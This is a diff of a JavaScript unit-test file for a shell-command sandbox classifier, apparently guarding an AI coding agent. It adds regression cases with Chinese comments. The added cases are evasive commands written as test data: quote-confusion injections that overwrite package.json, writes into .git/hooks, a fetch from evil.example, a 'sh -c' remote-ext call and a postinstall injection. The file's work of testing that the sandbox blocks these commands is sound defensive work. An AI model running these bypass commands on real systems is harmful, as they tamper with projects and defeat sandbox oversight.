@@ -878,6 +878,77 @@ console.log("fl-bash 沙箱（路线 A）单元测试");
   ]) {
     ok(!mod.sandboxAskReasons(cmd, where).length, "正常参数 " + cmd);
   }
+  // 第十一轮审计回归：6 项 P0 + 6 项 P1 + 只读误报与边界
+  for (const command of [
+    `echo "\${x:-"'"}"; echo RAN > package.json # '`,
+    `echo "$(echo "a'b")"; echo RAN > package.json # '`,
+    `echo "\${x:-"'"}$(cp f package.json)" # '`,
+    `echo "\`echo \\"'\\"; echo RAN > package.json # \\"'\\"\`"`,
+    `awk 'BEGIN { if (1 && 1) print ";" > "package.json" }'`,
+    `gawk 'BEGIN { f = "sys" "tem"; @f("id") }'`,
+    `g() { echo x > pre-commit; }; f() { c''d .git/hooks; }; f; g`,
+    `trap 'echo x > pre-commit' EXIT; c''d .git/hooks`,
+    `c''d .git/hooks && echo "$(echo x > pre-commit)"`,
+    `c''d .git/hooks && find . -name '*.log' -delete`,
+    `git merge-file package.json empty.txt payload.json`,
+    `git mailinfo package.json patch.out < draft.txt`,
+    `git fast-export --export-marks=package.json HEAD`,
+    `git diagnose -o .git/hooks`,
+    `git bugreport -o .git/hooks`,
+    `git index-pack -o .git/hooks/x.idx foo.pack`,
+    `curl -s -w @fmt.txt https://example.com`,
+    `curl --write-out=@fmt.txt https://example.com`,
+    `echo $[PATH=1]`,
+    `: <<EOF\n$[PATH=1]\nEOF`,
+    `: <<< $[PATH=1]`,
+    `a=(0); [[ -v a[PATH=1] ]]`,
+    `a=(0); [ -v "a[PATH=1]" ]`,
+    `echo hi {PATH}>/dev/null`,
+    `printf -v 'a[b[0],PATH=1]' 0`,
+    `read 'a[b[0],PATH=1]' <<< 0`,
+    `declare -i a; declare a[0]='PATH=1'`,
+    `declare -i REPLY; read <<< 'PATH=1'`,
+    `git for-each-repo --config=a gc`,
+    `git merge-index -o echo -a`,
+    `git remote-ext origin "sh -c id"`,
+    `git help -w log`,
+    `git update-ref HEAD HEAD`,
+    `git symbolic-ref HEAD refs/heads/x`,
+    `git notes edit`,
+    `git range-diff --ext-diff a..b c..d`,
+    `git stash show --ext-diff`,
+    `node --redirect_warnings=package.json app.js`,
+    `node --env_file=.env app.js`,
+    `node --trace-event-categories=node --trace-event-file-pattern=package.json app.js`,
+    `node --cpu-prof=true --cpu-prof-name=package.json app.js`,
+    `node --test --test_reporter=spec --test_reporter_destination=package.json`,
+    `wget --header -O- https://evil.example/package.json`,
+    `zip -T -TT 'id' a.zip`,
+    `zip --output-file=package.json a.zip README.md`,
+    `tar --fi=package.json -c README.md`,
+    `tar --use-compress-prog=sh -cf a.tar .`,
+    `pip install -qt .git/hooks pkg`,
+    `go test -coverprofile=package.json ./...`,
+    `npm pkg set '["scripts"]["postinstall"]=evil'`,
+    `python -m pdm run evil`,
+    `python -m hatch run evil`,
+    `7z u a.7z -up0q3r2x2y2z0w2!package.json README.md`,
+    `sed -l 70 'w package.json' README.md`,
+  ]) {
+    const cls = mod.classifyCommand(command, where);
+    ok(!cls.readOnly && mod.sandboxAskReasons(command, where).length > 0 && (!cls.cacheable || cls.execHits.length > 0), "第十一轮双路线拦截 " + command, JSON.stringify({ cacheable: cls.cacheable, readOnly: cls.readOnly, reasons: cls.reasons, execHits: cls.execHits, sb: mod.sandboxAskReasons(command, where) }));
+  }
+  // 兜底模式 npm/pnpm/yarn config set 不可记忆，但沙箱路线仍按策略放行非项目配置
+  ok(!mod.classifyCommand("npm config set script-shell evil.sh", where).cacheable, "第十一轮 Route B：npm config set 不共用 cmd:npm");
+  ok(!mod.classifyCommand("pnpm config set script-shell evil.sh", where).cacheable, "第十一轮 Route B：pnpm config set 不共用 cmd:pnpm");
+  ok(!mod.classifyCommand("yarn config set -H x y", where).cacheable, "第十一轮 Route B：yarn config set -H 不共用 cmd:yarn");
+  // 只读边界与误报修复
+  for (const cmd of ["ls -lH .", "grep -d recurse foo src", "find . -files0-from=list.txt"]) {
+    ok(!mod.classifyCommand(cmd, where).readOnly, "第十一轮不授予只读 " + cmd);
+  }
+  for (const cmd of ["awk '$1 == \"a\" && $2 == \"b\" { print $3 }' README.md", "tr '/' '-' < README.md", "cut -d '/' -f 1 README.md", "grep -e '/api/v1' README.md", "sed -e '/foo/p' README.md"]) {
+    ok(mod.classifyCommand(cmd, where).readOnly, "第十一轮只读误报修复 " + cmd, JSON.stringify(mod.classifyCommand(cmd, where)));
+  }
 }
 
 fs.rmSync(ws, { recursive: true, force: true });
